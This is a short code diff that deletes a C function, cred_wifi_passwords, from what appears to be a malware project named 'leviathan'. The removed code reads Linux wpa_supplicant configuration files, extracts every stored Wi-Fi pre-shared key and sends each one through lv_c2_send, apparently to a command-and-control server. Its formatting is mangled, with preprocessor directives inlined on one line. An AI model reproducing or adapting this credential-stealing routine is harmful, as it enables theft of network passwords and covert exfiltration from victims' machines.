@@ -1,3 +1,0 @@
-#include "../../include/leviathan.h"
-void cred_wifi_passwords(void){#ifdef __linux__int fd=open("/etc/wpa_supplicant.conf",O_RDONLY);if(fd<0)fd=open("/etc/wpa_supplicant/wpa_supplicant.conf",O_RDONLY);if(fd>=0){struct stat st;fstat(fd,&st);u8*data=(u8*)mmap(0,st.st_size,PROT_READ,MAP_PRIVATE,fd,0);if(data!=MAP_FAILED){char*psk=memmem(data,st.st_size,"psk=",4);while(psk){psk+=4;if(*psk=='"')psk++;char*end=strchr(psk,'
-');if(!end)end=strchr(psk,'"');if(end){u32 len=(u32)(end-psk);if(len<128)lv_c2_send((u8*)psk,len);}psk=memmem(psk,st.st_size-(psk-(char*)data),"psk=",4);}munmap(data,st.st_size);}close(fd);}#endif}
